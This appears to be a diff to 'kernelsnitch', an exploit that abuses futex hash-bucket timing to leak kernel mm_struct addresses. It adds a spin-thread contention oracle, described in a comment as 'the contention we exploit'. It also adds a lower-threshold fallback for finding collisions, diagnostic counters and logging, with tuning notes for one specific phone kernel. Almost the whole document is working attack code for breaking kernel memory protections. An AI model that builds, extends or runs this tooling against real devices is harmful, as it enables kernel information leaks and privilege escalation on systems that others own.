@@ -101,6 +101,11 @@ struct kernelsnitch_shared_state {
     size_t max_object_index;
     int exact_identity_partition;
 #endif
+    /* Diagnostic counters: slabs walked, mm-struct candidates probed, and
+     * futex-hash collisions accepted before a match. */
+    size_t diag_slabs;
+    size_t diag_candidates;
+    size_t diag_hits;
 
     enum kernelsnitch_state state;
 
@@ -131,7 +136,15 @@ static void *__do_increase(void *arg)
     struct inc_arg *inc_arg = (struct inc_arg *)arg;
     struct kernelsnitch_shared_state *ks = inc_arg->ks;
     size_t id = inc_arg->id;
-    SYSCHK(__futex((unsigned int *)&ks->inc_futex[id], FUTEX_WAIT_PRIVATE, 0, NULL, NULL, 0));
+#ifndef FUTEX_WAIT_BITSET_PRIVATE
+#define FUTEX_WAIT_BITSET_PRIVATE (FUTEX_WAIT_BITSET | FUTEX_PRIVATE_FLAG)
+#endif
+#ifndef FUTEX_WAKE_BITSET_PRIVATE
+#define FUTEX_WAKE_BITSET_PRIVATE (FUTEX_WAKE_BITSET | FUTEX_PRIVATE_FLAG)
+#endif
+    /* bitset=1 : a wake carrying any other bitset has to walk the entire chain
+     * while holding the bucket spinlock - that is the contention we exploit */
+    SYSCHK(__futex((unsigned int *)&ks->inc_futex[id], FUTEX_WAIT_BITSET_PRIVATE, 0, NULL, NULL, 1));
     free(inc_arg);
     return 0;
 }
@@ -171,6 +184,45 @@ static void __decrease(struct kernelsnitch_shared_state *ks)
     ks->increase_count = 0;
 }
 
+/* --- contention oracle -------------------------------------------------
+ * FUTEX_WAKE_PRIVATE(val=0) returns before walking the waiter chain, so a
+ * bucket full of sleepers is not measurably slower than an empty one (verified
+ * on the F956U kernel: candidates fall back to ~13 cycles once the sleepers are
+ * woken).  Keep the target bucket's spinlock genuinely contended instead, then
+ * any address that hashes into it must wait for that lock.
+ */
+static volatile int __spin_run;
+#define SPIN_THREADS 2
+struct spin_arg { struct kernelsnitch_shared_state *ks; int cpu; };
+static void *__spin_worker(void *arg)
+{
+    struct spin_arg *sa = (struct spin_arg *)arg;
+    struct kernelsnitch_shared_state *ks = sa->ks;
+    int cpu = sa->cpu;
+    free(sa);
+    /* off the measuring core so the lock really is held while we time */
+    if (cpu > 0) pin_to_core(cpu);
+    while (__atomic_load_n(&__spin_run, __ATOMIC_RELAXED))
+        syscall(SYS_futex, (unsigned int *)&ks->inc_futex[128],
+                FUTEX_WAKE_BITSET_PRIVATE, 1, NULL, NULL, 2);
+    return 0;
+}
+static void __spin_start(struct kernelsnitch_shared_state *ks, pthread_t *tids)
+{
+    __atomic_store_n(&__spin_run, 1, __ATOMIC_RELAXED);
+    for (int i = 0; i < SPIN_THREADS; ++i) {
+        struct spin_arg *sa = calloc(1, sizeof(*sa));
+        sa->ks = ks; sa->cpu = (i % 7) + 1;
+        SYSCHK(pthread_create(&tids[i], 0, __spin_worker, sa));
+    }
+}
+static void __spin_stop(pthread_t *tids)
+{
+    __atomic_store_n(&__spin_run, 0, __ATOMIC_RELAXED);
+    for (int i = 0; i < SPIN_THREADS; ++i)
+        SYSCHK(pthread_join(tids[i], NULL));
+}
+
 /**
  * Simple compare
  */
@@ -180,6 +232,37 @@ static void __decrease(struct kernelsnitch_shared_state *ks)
 #ifndef AVERAGE
 #define AVERAGE (1<<3)
 #endif
+static int __compare(const void *a, const void *b);
+
+/**
+ * Contention-aware variant of __measure(): counts how many of the N wakes had
+ * to spin on the bucket lock (samples far above the local median).  A single
+ * contended wake is a rare event (~100ns window vs ~us syscall), so the count
+ * rather than the minimum carries the signal.
+ */
+static size_t __measure_slow(
+    struct kernelsnitch_shared_state *ks, size_t futex_addr, size_t *med_out)
+{
+    size_t __times[REPEAT_MEASUREMENT];
+    size_t n = ks->repeat_measurement;
+    size_t t0, t1;
+    if (n > REPEAT_MEASUREMENT) n = REPEAT_MEASUREMENT;
+    for (size_t l = 0; l < n; ++l) {
+        t0 = rdtsc_begin();
+        SYSCHK(__futex((unsigned int *)futex_addr, FUTEX_WAKE_PRIVATE, 0, NULL, NULL, 0));
+        t1 = rdtsc_end();
+        __times[l] = t1 - t0;
+    }
+    qsort(__times, n, sizeof(size_t), __compare);
+    size_t med = __times[n / 2];
+    size_t lim = med * 3 + 30;
+    size_t cnt = 0;
+    for (size_t l = 0; l < n; ++l)
+        if (__times[l] > lim) ++cnt;
+    if (med_out) *med_out = med;
+    return cnt;
+}
+
 static int __compare(const void *a, const void *b)
 {
     return (*(size_t *)a - *(size_t *)b);
@@ -245,6 +328,7 @@ static void *__mm_leak(void *arg)
         if (ks->exact_identity_partition && coarse_end > range->end)
             coarse_end = range->end;
         for (size_t slab_addr = coarse_addr; (slab_addr < coarse_end) && !ks->found; slab_addr += mm_slab_sz) {
+            ks->diag_slabs++;
             size_t first_candidate =
                 slab_addr + ks->min_object_index * ks->mm_struct_sz;
             size_t candidate_end =
@@ -252,9 +336,12 @@ static void *__mm_leak(void *arg)
             if (candidate_end > slab_addr + mm_slab_sz)
                 candidate_end = slab_addr + mm_slab_sz;
             for (size_t mm_struct_candidate = first_candidate; (mm_struct_candidate < candidate_end) && !ks->found; mm_struct_candidate += ks->mm_struct_sz) {
+                ks->diag_candidates++;
 #else
         for (size_t slab_addr = coarse_addr; (slab_addr < coarse_end) && !ks->found; slab_addr += mm_slab_sz) {
+            ks->diag_slabs++;
             for (size_t mm_struct_candidate = slab_addr; (mm_struct_candidate < slab_addr + mm_slab_sz) && !ks->found; mm_struct_candidate += ks->mm_struct_sz) {
+                ks->diag_candidates++;
 #endif
 
                 size_t found_hash = 1;
@@ -263,6 +350,7 @@ static void *__mm_leak(void *arg)
                     for (size_t i = 1; i < ks->collisions && found_hash; ++i)
                         found_hash = (futex_hash(ks->futex_addrs[0], mm_struct_candidate) == futex_hash(ks->futex_addrs[i], mm_struct_candidate));
                     if (found_hash) {
+                        ks->diag_hits++;
                         ks->mm_struct = mm_struct_candidate;
                         ks->found = 1;
                         break;
@@ -282,6 +370,7 @@ static void *__mm_leak(void *arg)
                         for (size_t i = 1; i < ks->collisions && found_hash; ++i)
                             found_hash = (futex_hash(ks->futex_addrs[0], __mm_struct_candidate) == futex_hash(ks->futex_addrs[i], __mm_struct_candidate));
                         if (found_hash) {
+                            ks->diag_hits++;
                             if (ks->verbose)
                                 pr_info("found mm_struct %016zx\n", __mm_struct_candidate);
                             ks->mm_struct = __mm_struct_candidate;
@@ -417,6 +506,11 @@ void kernelsnitch_find_collisions(struct kernelsnitch_shared_state *ks)
 #define KERNELSNITCH_COLLISION_CONFIRMATIONS 3
 #endif
     size_t count = 0;
+    int __spin_mode = getenv("KSNITCH_SPIN_ORACLE") != NULL;
+    int __ctrl_mode = getenv("KSNITCH_ORACLE_CONTROL") != NULL;
+    long __scan_limit = getenv("KSNITCH_SCAN_LIMIT") ? atol(getenv("KSNITCH_SCAN_LIMIT")) : 0;
+    size_t spin_thr = 6;
+    size_t spin_max = 0;
     size_t wanted;
     size_t futex_addr;
     size_t id;
@@ -445,17 +539,63 @@ void kernelsnitch_find_collisions(struct kernelsnitch_shared_state *ks)
 
     // piled-up hash bucket ID 128
     // here, I append 4096 futexes to this hash bucket creating a distinction between most other empty or lightly populated ones
-    __increase(ks, ID, ks->appended_futexes);
+    /* spin oracle keeps the lock hot without 4096 sleepers */
+    pthread_t __spin_tid[SPIN_THREADS];
+    if (__spin_mode) {
+        if (!__ctrl_mode) {
+            __increase(ks, ID, ks->appended_futexes);
+            usleep(100000);
+            __spin_start(ks, __spin_tid);
+            usleep(50000);
+        }
+        /* calibration: the contended address itself must be visibly slower */
+        size_t __mh, __mr;
+        size_t __cal_hot = __measure_slow(ks, (size_t)&ks->inc_futex[128], &__mh);
+        size_t __cal_ref = __measure_slow(ks, (size_t)&ks->futexes[0], &__mr);
+        /* the bucket lock is held for a whole chain walk (~usec), so the median
+         * of a colliding address jumps ~8x; use the median as the score */
+        spin_thr = __mr * 2 + 10;
+        pr_info("[ksnitch] spin ctrl=%d cal hot=%zu(med=%zu) ref=%zu(med=%zu) gate=%zu approx=%zu threads=%d\n",
+                __ctrl_mode, __cal_hot, __mh, __cal_ref, __mr, spin_thr, approx_time, SPIN_THREADS);
+    } else {
+        __increase(ks, ID, ks->appended_futexes);
+    }
     if (ks->verbose) pr_info("start finding collisisons\n");
 
     // find futex user space address which collide with the piled-up hash bucket ID 128
     ks->futex_addrs[0] = (size_t)&ks->inc_futex[ID];
     if (ks->verbose) pr_info("target    %016zx\n", ks->futex_addrs[0]);
-    for (size_t i = 2; i < ks->total_futexes && count < wanted; ++i) {
-        id = (i * KS_PAGE_SIZE) | (i * 8 % KS_PAGE_SIZE);
+    size_t __i_limit = ks->total_futexes;
+    if (__scan_limit > 0 && (size_t)__scan_limit < __i_limit)
+        __i_limit = (size_t)__scan_limit;
+    for (size_t i = 2; i < __i_limit && count < wanted; ++i) {
+        id = (i * KS_PAGE_SIZE); /* diag: page-aligned so our hash == kernel hash */
         if (id >= FUTEX_SZ)
             break;
         futex_addr = (size_t)&ks->futexes[id];
+        /* first touch on a fresh page costs a fault (~us) and looks exactly
+         * like a piled-up bucket, so make the page present before timing */
+        *(volatile unsigned int *)futex_addr = 0;
+        if (__spin_mode) {
+            size_t med;
+            __measure_slow(ks, futex_addr, &med);
+            ks->times[i] = med;
+            if (med > spin_max) spin_max = med;
+            if (med >= spin_thr && med >= 5000) {
+                int ok = 1;
+                for (size_t c = 1; c < 3; ++c) {
+                    size_t m2;
+                    __measure_slow(ks, futex_addr, &m2);
+                    if (m2 < spin_thr) { ok = 0; break; }
+                }
+                if (ok) {
+                    count++;
+                    ks->futex_addrs[count] = futex_addr;
+                    pr_info("[ksnitch] spin cand %016zx med=%zu\n", futex_addr, med);
+                }
+            }
+            continue;
+        }
         ks->times[i] = __measure(ks, futex_addr);
         if (ks->times[i] > (approx_time*KERNELSNITCH_THRESHOLD_MULT)) {
             int confirmed = 1;
@@ -474,6 +614,96 @@ void kernelsnitch_find_collisions(struct kernelsnitch_shared_state *ks)
             ks->futex_addrs[count] = futex_addr;
             if (ks->verbose) pr_info("  %016zx\n", futex_addr);
         }
+    }
+#ifndef KERNELSNITCH_FALLBACK_MULT
+#define KERNELSNITCH_FALLBACK_MULT 4
+#endif
+#if KERNELSNITCH_FALLBACK_MULT > 0
+    if (wanted != count) {
+        /* Second chance over the cached timing profile.  On this device the
+         * uncontended floor is ~21 cycles, real collisions land at ~360 and
+         * the plain MULT=10 gate is simply too coarse: a single noisy baseline
+         * sample (68) pushes the gate above every real collision.  Reuse the
+         * already-measured times[] instead of paying another full 4096*128
+         * pass, and gate at a lower multiple with the same 3 confirmations. */
+        size_t fallback = approx_time * KERNELSNITCH_FALLBACK_MULT;
+        for (size_t i = 2; i < ks->total_futexes && count < wanted; ++i) {
+            size_t id2 = (i * KS_PAGE_SIZE) | (i * 8 % KS_PAGE_SIZE);
+            if (id2 >= FUTEX_SZ)
+                break;
+            if (ks->times[i] <= fallback)
+                continue;
+            int already = 0;
+            for (size_t j = 1; j <= count; ++j) {
+                if (ks->futex_addrs[j] == (size_t)&ks->futexes[id2]) {
+                    already = 1;
+                    break;
+                }
+            }
+            if (already)
+                continue;
+            size_t futex_addr2 = (size_t)&ks->futexes[id2];
+            int confirmed2 = 1;
+            for (size_t c = 0; c < KERNELSNITCH_COLLISION_CONFIRMATIONS; ++c) {
+                if (__measure(ks, futex_addr2) <= fallback) {
+                    confirmed2 = 0;
+                    break;
+                }
+            }
+            if (!confirmed2)
+                continue;
+            count++;
+            ks->futex_addrs[count] = futex_addr2;
+        }
+        if (count == wanted)
+            pr_info("ksnitch fallback recovered collisions=%zd gate=%zd\n",
+                    count, fallback);
+    }
+#endif
+    if (__spin_mode) {
+        size_t stat_slow = 0, stat_n = 0, i2;
+        for (i2 = 2; i2 < ks->total_futexes; ++i2) {
+            if (!ks->times[i2] && i2 >= ks->total_futexes) continue;
+            ++stat_n;
+            if (ks->times[i2] >= spin_thr) ++stat_slow;
+        }
+        pr_info("[ksnitch] spin scan n=%zu slow=%zu maxmed=%zu gate=%zu found=%zu/%zu\n",
+                stat_n, stat_slow, spin_max, spin_thr, count, wanted);
+        {
+            size_t h38 = 0, h100 = 0, h1k = 0, h10k = 0;
+            for (i2 = 2; i2 < ks->total_futexes; ++i2) {
+                size_t v = ks->times[i2];
+                if (v >= 38) ++h38;
+                if (v >= 100) ++h100;
+                if (v >= 1000) ++h1k;
+                if (v >= 10000) ++h10k;
+            }
+            pr_info("[ksnitch] med hist ge38=%zu ge100=%zu ge1k=%zu ge10k=%zu\n",
+                    h38, h100, h1k, h10k);
+        }
+        /* top hits, whether or not they passed the gate */
+        for (size_t r = 0; r < 6; ++r) {
+            size_t best = 0, best_i = 0;
+            for (i2 = 2; i2 < ks->total_futexes; ++i2) {
+                size_t c2 = ks->times[i2];
+                if (c2 > best) { best = c2; best_i = i2; }
+            }
+            if (!best_i) break;
+            pr_info("[ksnitch] top med=%zu at %016zx\n", best,
+                    (size_t)&ks->futexes[best_i * KS_PAGE_SIZE]);
+            ks->times[best_i] = 0;
+        }
+    }
+    {
+        size_t stat_slow = 0, stat_n = 0, i2;
+        for (i2 = 2; i2 < ks->total_futexes; ++i2) {
+            if (!ks->times[i2]) continue;
+            ++stat_n;
+            if (ks->times[i2] > approx_time * KERNELSNITCH_THRESHOLD_MULT) ++stat_slow;
+        }
+        pr_info("[ksnitch] scan approx=%zu mult=%d scanned=%zu slow=%zu gate=%zu\n",
+                approx_time, (int)KERNELSNITCH_THRESHOLD_MULT, stat_n, stat_slow,
+                approx_time * KERNELSNITCH_THRESHOLD_MULT);
     }
     if (wanted == count) {
         if (ks->verbose) pr_info("found %zd collisisons\n", count);
@@ -497,6 +727,26 @@ void kernelsnitch_find_collisions(struct kernelsnitch_shared_state *ks)
                        min_t, max_t, n_t ? sum_t / n_t : 0, n_t);
         }
         ks->state = KERNELSNITCH_COLLISIONS_NOT_FOUND;
+    }
+    {
+        size_t k3, n3 = count + 1;
+        size_t on[40], off[40];
+        if (n3 > 40) n3 = 40;
+        for (k3 = 0; k3 < n3; ++k3)
+            on[k3] = __measure(ks, ks->futex_addrs[k3]);
+        if (__spin_mode) {
+            if (!__ctrl_mode)
+            __spin_stop(__spin_tid);
+            __decrease(ks);
+        } else {
+            __decrease(ks);
+        }
+        for (k3 = 0; k3 < n3; ++k3) {
+            off[k3] = __measure(ks, ks->futex_addrs[k3]);
+            pr_info("[ksnitch] cand addr=%016zx on=%zu off=%zu\n",
+                    (size_t)ks->futex_addrs[k3], on[k3], off[k3]);
+        }
+        return;
     }
     __decrease(ks);
 }
